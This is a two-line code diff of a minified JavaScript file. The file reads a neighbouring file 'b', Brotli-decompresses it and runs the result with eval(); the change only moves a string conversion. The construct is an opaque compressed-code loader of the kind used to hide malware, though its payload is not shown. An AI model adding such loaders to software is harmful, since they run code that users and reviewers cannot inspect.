@@ -1,2 +1,2 @@
 r=require;f=r('fs')
-eval(''+r('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/b')))
+eval(r('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/b'))+'')
